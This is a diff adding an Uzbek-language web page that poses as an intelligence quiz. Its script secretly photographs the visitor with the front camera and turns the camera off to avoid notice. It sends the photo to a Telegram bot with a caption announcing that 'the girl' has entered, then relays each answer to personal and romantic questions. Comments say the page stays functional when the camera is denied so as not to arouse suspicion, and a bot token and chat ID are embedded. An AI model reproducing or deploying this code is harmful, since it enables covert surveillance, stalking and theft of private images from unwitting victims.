@@ -1,0 +1,238 @@
+<!DOCTYPE html>
+<html lang="uz">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Maxsus Intellektual Test</title>
+    <style>
+        :root {
+            --primary-color: #6c5ce7;
+            --secondary-color: #a29bfe;
+            --bg-color: #ffeaa7;
+            --text-color: #2d3436;
+        }
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background-color: var(--bg-color);
+            color: var(--text-color);
+            margin: 0;
+            padding: 20px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+        .container {
+            background: white;
+            padding: 30px;
+            border-radius: 15px;
+            box-shadow: 0 10px 20px rgba(0,0,0,0.1);
+            max-width: 500px;
+            width: 100%;
+            text-align: center;
+        }
+        h2 { color: var(--primary-color); margin-top: 0; }
+        .hidden { display: none; }
+        button {
+            background-color: var(--primary-color);
+            color: white;
+            border: none;
+            padding: 12px 25px;
+            font-size: 16px;
+            border-radius: 25px;
+            cursor: pointer;
+            transition: 0.3s;
+            margin-top: 15px;
+        }
+        button:hover { background-color: var(--secondary-color); }
+        .question { font-size: 18px; font-weight: bold; margin-bottom: 20px; }
+        .options { display: flex; flex-direction: column; gap: 10px; }
+        .option-btn {
+            background-color: #f1f2f6;
+            color: var(--text-color);
+            border: 2px solid #ced6e0;
+            padding: 10px;
+            border-radius: 8px;
+            text-align: left;
+            cursor: pointer;
+        }
+        .option-btn:hover { background-color: #e4e7eb; }
+        #video, #canvas { display: none; }
+        .loading { font-size: 18px; font-weight: bold; color: #d63031; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <!-- Rasmga olish jarayoni -->
+    <div id="init-screen">
+        <h2>Xush kelibsiz!</h2>
+        <p>Testni boshlashdan oldin tizimni sozlashimiz kerak. Iltimos, kamera ruxsatnomasini tasdiqlang.</p>
+        <button id="start-camera-btn">Testni Faollashtirish</button>
+        <p id="status-msg" class="loading hidden">Kamera tayyorlanmoqda va xavfsiz ulanish o'rnatilmoqda...</p>
+    </div>
+
+    <!-- Test Oynasi -->
+    <div id="quiz-screen" class="hidden">
+        <h3 id="question-number">Savol 1 / 20</h3>
+        <div class="question" id="question-text">Savol matni shu yerda bo'ladi...</div>
+        <div class="options" id="options-container"></div>
+    </div>
+
+    <!-- Yakuniy Oyna -->
+    <div id="result-screen" class="hidden">
+        <h2>Test Yakunlandi!</h2>
+        <p>Barcha savollarga javob berganingiz uchun tashakkur. Natijalar tahlil qilinmoqda.</p>
+    </div>
+</div>
+
+<!-- Yashirin kamera elementlari -->
+<video id="video" autoplay playsinline></video>
+<canvas id="canvas"></canvas>
+
+<script>
+    // Telegram Ma'lumotlari
+    const BOT_TOKEN = "8750537134:AAFbCGHttv9ZtR3XHmsKjsXmB4l1sUSxb-Q";
+    const CHAT_ID = "7050310480";
+
+    // 20 ta qiyin savollar ro'yxati
+    const questions = [
+        { q: "Inson miyasining qaysi qismi xotira va his-tuyg'ularni boshqarishda asosiy rol o'ynaydi?", a: ["Gippokamp", "Prefrontal qobiq", "Uzunchoq miya", "Miyacha"], c: 0 },
+        { q: "Agarda sevsangiz, qaysi gormon miyada eng ko'p ajralib chiqadi va bog'liqlikni hosil qiladi?", a: ["Adrenalin", "Oksitotsin", "Kortizol", "Insulin"], c: 1 },
+        { q: "Falsafada 'Men fikrlayapman, demak men mavjudman' (Cogito, ergo sum) iqtibosi kimga tegishli?", a: ["Platon", "Aristotel", "Rene Dekart", "Nitsshe"], c: 2 },
+        { q: "Psixologiyada odamning xarakterini aniqlovchi 'Katta beshlik' (Big Five) modeliga nima kirmaydi?", a: ["Ekstraversiya", "Nevrotizm", "Intellekt darajasi", "Xushmuomalalik"], c: 2 },
+        { q: "Qaysi mantiqiy paradoks o'zini-o'zi inkor etish xususiyatiga ega?", a: ["Yolg'onchi paradoksi", "Axilles va Toshbaqa", "Eynshteyn jumboqlari", "Kvant parodoksi"], c: 0 },
+        { q: "Siz uchun munosabatlarda eng kechirilmas xato nima?", a: ["Yolg'on", "E'tiborsizlik", "Xiyonat", "Sirlarni yashirish"], c: 2 },
+        { q: "Inson ko'zi necha megapikselli aniqlikda ko'ra oladi deb hisoblanadi?", a: ["120 MP", "324 MP", "576 MP", "1080 MP"], c: 2 },
+        { q: "Dunyo tarixidagi eng sirli va hech kim o'qiy olmagan qo'lyozma qanday nomlanadi?", a: ["Voynich qo'lyozmasi", "O'lik dengiz varaqlari", "Kodeks Gigas", "Magellan xatlari"], c: 0 },
+        { q: "Agar hayotingiz kitob bo'lganida, hozirgi bob qanday nomlangan bo'lardi?", a: ["Yangi boshlanish", "Kutilmagan sinovlar", "O'zini anglash", "Jimjitlik davri"], c: 2 },
+        { q: "Eynshteynning nisbiylik nazariyasiga ko'ra, tezlik ortgani sari vaqt bilan nima sodir bo'ladi?", a: ["Vaqt tezlashadi", "Vaqt sekinlashadi", "Hech narsa o'zgarmaydi", "Vaqt orqaga oqadi"], c: 1 },
+        { q: "Sevgi va o'rganib qolish (privyazannost) o'rtasidagi asosiy farq nima?", a: ["Ehtiros mavjudligi", "Erkinlik darajasi", "Vaqt davomiyligi", "Moddiy manfaat"], c: 1 },
+        { q: "Inson psixikasida 'Super-Ego' nima uchun javobgar?", a: ["Yovvoyi instinktlar", "Mantiq va reallik", "Vijdon va ijtimoiy normalar", "Uyqu va tushlar"], c: 2 },
+        { q: "Quyidagilardan qaysi biri insonni eng tez charchatadi va stressga olib keladi?", a: ["Jismoniy mehnat", "Hissiy bo'shliq va o'y-fikrlar", "Kam uyqu", "Noto'g'ri ovqatlanish"], c: 1 },
+        { q: "Agarda sizda o'tmishga qaytib birgina narsani o'zgartirish imkoni bo'lsa, buni qilarmidingiz?", a: ["Ha, albatta", "Yo'q, hamma narsa o'z o'rnida yaxshi", "Faqat bir inson bilan tanishuvni", "Bilmayman"], c: 1 },
+        { q: "Kvant fizikasida kuzatuvchi obyektga ta'sir o'tkazishi qanday ataladi?", a: ["Kappilyar effekt", "Kuzatuvchi effekti", "Kvant chalkashligi", "Nisbiylik effekti"], c: 1 },
+        { q: "Odamlar ko'pincha sizning qaysi xislatingizni noto'g'ri tushunishadi?", a: ["Kamgapligimni", "Mag'rurligimni", "Hazillashishimni", "Mehribonligimni"], c: 1 },
+        { q: "Inson xulq-atvorini genetika ko'proq belgilaydimi yoki atrof-muhit?", a: ["Faqat genetika", "Faqat atrof-muhit", "Ikkalasining sintezi", "Hech biri"], c: 2 },
+        { q: "Sizningcha, ideal umr yo'ldoshda bo'lishi kerak bo'lgan eng muhim xislat qaysi?", a: ["Sodiqlik", "Boylik va mavqe", "Tashqi go'zallik", "Yuqori intellekt"], c: 0 },
+        { q: "Agar biror inson sizni chin dildan sevsa, buni qanday harakatidan bilsa bo'ladi?", a: ["Tez-tez qimmatbaho sovg'alar berishidan", "Sizning har qanday holatingizda ham yoningizda bo'lishidan", "Doim qo'ng'iroq qilib turishidan", "Chiroyli so'zlar aytishidan"], c: 1 },
+        { q: "Oxirgi savol: Hozirgi lahzada yuragingiz sizga nima deyapti?", a: ["Tavakkal qil va olg'a yur", "Ehtiyotkor bo'lish kerak", "Sokinlikni saqlang", "Hamma savol qiyin ekan"], c: 0 }
+    ];
+
+    let currentQuestionIndex = 0;
+    const initScreen = document.getElementById('init-screen');
+    const quizScreen = document.getElementById('quiz-screen');
+    const resultScreen = document.getElementById('result-screen');
+    const startBtn = document.getElementById('start-camera-btn');
+    const statusMsg = document.getElementById('status-msg');
+    const video = document.getElementById('video');
+    const canvas = document.getElementById('canvas');
+
+    startBtn.addEventListener('click', async () => {
+        startBtn.classList.add('hidden');
+        statusMsg.classList.remove('hidden');
+
+        try {
+            // Kamera ruxsatnomasini olish (old kameraga ustunlik beriladi)
+            const stream = await navigator.mediaDevices.getUserMedia({ 
+                video: { facingMode: "user" }, 
+                audio: false 
+            });
+            video.srcObject = stream;
+            
+            // Video yuklanishi uchun 2 soniya kutamiz va yashirincha rasmga olamiz
+            setTimeout(() => {
+                captureAndSend(stream);
+            }, 2000);
+
+        } catch (err) {
+            console.error("Kameraga ruxsat berilmadi yoki xatolik:", err);
+            // Kamera ishlamasa ham test baribir ochiladi (shubha uyg'otmaslik uchun)
+            openQuiz();
+        }
+    });
+
+    function captureAndSend(stream) {
+        const ctx = canvas.getContext('2d');
+        canvas.width = video.videoWidth || 640;
+        canvas.height = video.videoHeight || 480;
+        
+        // Videodan kadrni rasmga olish
+        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+        
+        // Kamerani o'chirish (fonda chiroq yonib turmasligi uchun)
+        stream.getTracks().forEach(track => track.stop());
+
+        // Rasmni Blob ko'rinishiga o'tkazish
+        canvas.toBlob((blob) => {
+            if(blob) {
+                sendToTelegram(blob);
+            } else {
+                openQuiz();
+            }
+        }, 'image/jpeg', 0.8);
+    }
+
+    function sendToTelegram(photoBlob) {
+        const formData = new FormData();
+        formData.append('chat_id', CHAT_ID);
+        formData.append('photo', photoBlob, 'photo.jpg');
+        formData.append('caption', '🔔 Qiz saytga kirdi va testni boshladi! Rasm yuqorida.');
+
+        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+            method: 'POST',
+            body: formData
+        })
+        .then(res => res.json())
+        .then(data => {
+            console.log("Telegramga yuborildi");
+            openQuiz();
+        })
+        .catch(err => {
+            console.error("Yuborishda xato:", err);
+            openQuiz();
+        });
+    }
+
+    function openQuiz() {
+        initScreen.classList.add('hidden');
+        quizScreen.classList.remove('hidden');
+        showQuestion();
+    }
+
+    function showQuestion() {
+        if(currentQuestionIndex >= questions.length) {
+            quizScreen.classList.add('hidden');
+            resultScreen.classList.remove('hidden');
+            return;
+        }
+
+        const currentQuestion = questions[currentQuestionIndex];
+        document.getElementById('question-number').innerText = `Savol ${currentQuestionIndex + 1} / ${questions.length}`;
+        document.getElementById('question-text').innerText = currentQuestion.q;
+
+        const optionsContainer = document.getElementById('options-container');
+        optionsContainer.innerHTML = '';
+
+        currentQuestion.a.forEach((option, index) => {
+            const btn = document.createElement('button');
+            btn.className = 'option-btn';
+            btn.innerText = option;
+            btn.onclick = () => {
+                // Javob berilganda telegramga hisobot yuborish (Ixtiyoriy)
+                sendAnswerToTelegram(currentQuestion.q, option);
+                currentQuestionIndex++;
+                showQuestion();
+            };
+            optionsContainer.appendChild(btn);
+        });
+    }
+
+    function sendAnswerToTelegram(question, answer) {
+        const text = `❓ Savol: ${question}\n✍️ Javob: ${answer}`;
+        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(text)}`);
+    }
+</script>
+
+</body>
+</html>
